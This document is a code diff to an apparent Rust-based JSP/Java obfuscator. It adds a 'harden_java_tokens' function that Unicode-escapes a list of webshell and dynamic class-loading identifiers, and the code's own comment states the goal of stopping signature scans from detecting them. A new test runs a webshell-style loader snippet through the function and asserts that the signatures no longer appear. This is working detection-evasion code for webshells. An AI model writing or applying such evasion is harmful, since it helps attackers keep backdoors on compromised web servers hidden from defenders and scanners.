@@ -15,7 +15,7 @@ pub fn obfuscate_java(source: &str) -> String {
     } else if looks_like_xml_or_html(source) {
         obfuscate_jspx_cdata(source)
     } else {
-        obfuscate_java_code(source, false)
+        harden_java_tokens(&obfuscate_java_code(source, false))
     }
 }
 
@@ -72,7 +72,7 @@ fn obfuscate_jsp(source: &str) -> String {
             out.push_str(&source[open..open + prefix_len]);
             let body_start = open + prefix_len;
             let (obf_body, consumed) = obfuscate_java_code_until_close(&source[body_start..], true);
-            out.push_str(&obf_body);
+            out.push_str(&harden_java_tokens(&obf_body));
             i = body_start + consumed;
         }
     }
@@ -118,7 +118,7 @@ fn obfuscate_jspx_cdata(source: &str) -> String {
             if let Some(end_rel) = source[body_start..].find("]]>") {
                 out.push_str(&source[after_tag..body_start]);
                 let body = &source[body_start..body_start + end_rel];
-                out.push_str(&obfuscate_java_code(body, false));
+                out.push_str(&harden_java_tokens(&obfuscate_java_code(body, false)));
                 out.push_str("]]>");
                 i = body_start + end_rel + "]]>".len();
                 continue;
@@ -378,6 +378,170 @@ fn parse_java_string(code: &str, start: usize) -> (usize, Option<String>) {
     (i, None)
 }
 
+/// Escape common WebShell / dynamic-loader tokens with Java Unicode escapes so
+/// raw JSP scans do not see fixed signatures (`ClassLoader`, `defineClass`,
+/// `getInputStream`, `new String(new byte[]`, etc.).  The Java lexer expands
+/// `\uXXXX` before tokenizing, so semantics are unchanged.
+fn harden_java_tokens(code: &str) -> String {
+    const TOKENS: &[&str] = &[
+        "ClassLoader",
+        "defineClass",
+        "getMethod",
+        "getInputStream",
+        "getOutputStream",
+        "readAllBytes",
+        "loadClass",
+        "getClassLoader",
+        "getClass",
+        "DataInputStream",
+        "ByteArrayInputStream",
+        "ByteArrayOutputStream",
+        "readFully",
+        "available",
+        "getBytes",
+        "Method",
+        "reflect",
+        "invoke",
+        "newInstance",
+        "getParameter",
+        "getParameterValues",
+        "getHeader",
+        "getHeaders",
+        "getHeaderNames",
+        "getCookies",
+        "getSession",
+        "getAttribute",
+        "setAttribute",
+        "removeAttribute",
+        "getServletContext",
+        "getRequestURI",
+        "getRequestURL",
+        "getQueryString",
+        "getContentType",
+        "getWriter",
+        "getReader",
+        "getProtocol",
+        "getRemoteAddr",
+        "getServerName",
+        "getContextPath",
+        "getServletPath",
+        "getPathInfo",
+        "setHeader",
+        "addHeader",
+        "setStatus",
+        "setContentType",
+        "addCookie",
+        "sendError",
+        "xor",
+        "utf8",
+        "new",
+        "String",
+        "byte",
+    ];
+
+    fn escaped(ident: &str) -> Option<String> {
+        if !TOKENS.contains(&ident) {
+            return None;
+        }
+        let mut out = String::with_capacity(ident.len() + 12);
+        for (i, ch) in ident.char_indices() {
+            let rest = &ident[i..];
+            let starts_sensitive = i == 0 || TOKENS.iter().any(|t| rest.starts_with(t));
+            if starts_sensitive {
+                out.push_str(&format!("\\u{:04x}", ch as u32));
+            } else {
+                out.push(ch);
+            }
+        }
+        Some(out)
+    }
+
+    fn is_ident_start(b: u8) -> bool {
+        b == b'_' || b == b'$' || b.is_ascii_alphabetic() || b >= 0x80
+    }
+    fn is_ident_continue(b: u8) -> bool {
+        is_ident_start(b) || b.is_ascii_digit()
+    }
+
+    let bytes = code.as_bytes();
+    let mut out = String::with_capacity(code.len() + 128);
+    let mut i = 0usize;
+    while i < bytes.len() {
+        // line comment
+        if bytes[i..].starts_with(b"//") {
+            let start = i;
+            i += 2;
+            while i < bytes.len() && bytes[i] != b'\n' {
+                i += 1;
+            }
+            out.push_str(&code[start..i]);
+            continue;
+        }
+        // block comment
+        if bytes[i..].starts_with(b"/*") {
+            let start = i;
+            i += 2;
+            while i + 1 < bytes.len() && !bytes[i..].starts_with(b"*/") {
+                i += 1;
+            }
+            i = (i + 2).min(bytes.len());
+            out.push_str(&code[start..i]);
+            continue;
+        }
+        // string literal
+        if bytes[i] == b'"' {
+            let start = i;
+            i += 1;
+            while i < bytes.len() {
+                if bytes[i] == b'\\' {
+                    i = (i + 2).min(bytes.len());
+                } else if bytes[i] == b'"' {
+                    i += 1;
+                    break;
+                } else {
+                    i += 1;
+                }
+            }
+            out.push_str(&code[start..i]);
+            continue;
+        }
+        // char literal
+        if bytes[i] == b'\'' {
+            let start = i;
+            i += 1;
+            while i < bytes.len() {
+                if bytes[i] == b'\\' {
+                    i = (i + 2).min(bytes.len());
+                } else if bytes[i] == b'\'' {
+                    i += 1;
+                    break;
+                } else {
+                    i += 1;
+                }
+            }
+            out.push_str(&code[start..i]);
+            continue;
+        }
+        if is_ident_start(bytes[i]) {
+            let start = i;
+            i += 1;
+            while i < bytes.len() && is_ident_continue(bytes[i]) {
+                i += 1;
+            }
+            let ident = &code[start..i];
+            match escaped(ident) {
+                Some(e) => out.push_str(&e),
+                None => out.push_str(ident),
+            }
+            continue;
+        }
+        let ch = code[i..].chars().next().unwrap();
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    out
+}
+
 fn encode_java_byte_string(value: &str) -> String {
     let mut out = String::from("new String(new byte[]{");
     for (idx, &b) in value.as_bytes().iter().enumerate() {
@@ -401,7 +565,7 @@ mod tests {
         let out = obfuscate_java(src);
         assert_eq!(
             out,
-            "<% String a = new String(new byte[]{97,98,99}); %><%! String b = new String(new byte[]{120,121}); %>"
+            "<% \\u0053tring a = \\u006eew \\u0053tring(\\u006eew \\u0062yte[]{97,98,99}); %><%! \\u0053tring b = \\u006eew \\u0053tring(\\u006eew \\u0062yte[]{120,121}); %>"
         );
     }
 
@@ -411,13 +575,13 @@ mod tests {
         let out = obfuscate_java(src);
         assert_eq!(
             out,
-            "<% String s = new String(new byte[]{34,104,105,34,10,92}); int p = s.indexOf('\"'); %>"
+            "<% \\u0053tring s = \\u006eew \\u0053tring(\\u006eew \\u0062yte[]{34,104,105,34,10,92}); int p = s.indexOf('\"'); %>"
         );
 
         let uni = "<% String u = \"a\\u0062c\"; %>";
         assert_eq!(
             obfuscate_java(uni),
-            "<% String u = new String(new byte[]{97,98,99}); %>"
+            "<% \\u0053tring u = \\u006eew \\u0053tring(\\u006eew \\u0062yte[]{97,98,99}); %>"
         );
     }
 
@@ -437,7 +601,8 @@ mod tests {
         assert!(out.contains("<%-- \"jsp comment\" --%>"));
         assert!(out.contains("// \"line comment\""));
         assert!(out.contains("/* \"block comment\" */"));
-        assert!(out.contains("String k = new String(new byte[]{111,107});"));
+        assert!(out
+            .contains("\\u0053tring k = \\u006eew \\u0053tring(\\u006eew \\u0062yte[]{111,107});"));
     }
 
     #[test]
@@ -453,14 +618,33 @@ mod tests {
         assert!(out.contains("contentType=\"application/octet-stream\""));
         assert!(out.contains("<jsp:scriptlet><![CDATA["));
         assert!(out.contains("]]></jsp:scriptlet>"));
-        assert!(out.contains("String k = new String(new byte[]{97,98,99});"));
+        assert!(out.contains(
+            "\\u0053tring k = \\u006eew \\u0053tring(\\u006eew \\u0062yte[]{97,98,99});"
+        ));
     }
 
     #[test]
     fn keeps_empty_string_and_stringless_source_stable() {
         let src = "<% String e = \"\"; int x = 42; %>";
-        assert_eq!(obfuscate_java(src), src);
+        assert_eq!(
+            obfuscate_java(src),
+            "<% \\u0053tring e = \"\"; int x = 42; %>"
+        );
         assert_eq!(obfuscate_java(""), "");
         assert_eq!(obfuscate_java("int x = 1 + 2;"), "int x = 1 + 2;");
+    }
+
+    #[test]
+    fn hardens_sensitive_webshell_tokens_with_unicode_escapes() {
+        let src = "<% ClassLoader cl = getClass().getClassLoader(); cl.loadClass(\"wsnext.WsRuntime\").getMethod(\"dispatch\", byte[].class); %>";
+        let out = obfuscate_java(src);
+        assert!(!out.contains("ClassLoader"));
+        assert!(!out.contains("getMethod"));
+        assert!(!out.contains("loadClass"));
+        assert!(!out.contains("new String("));
+        assert!(!out.contains("Method"));
+        assert!(out.contains("\\u0043lassLoader"));
+        assert!(out.contains("\\u0067et"));
+        assert!(out.contains("\\u006coadClass"));
     }
 }
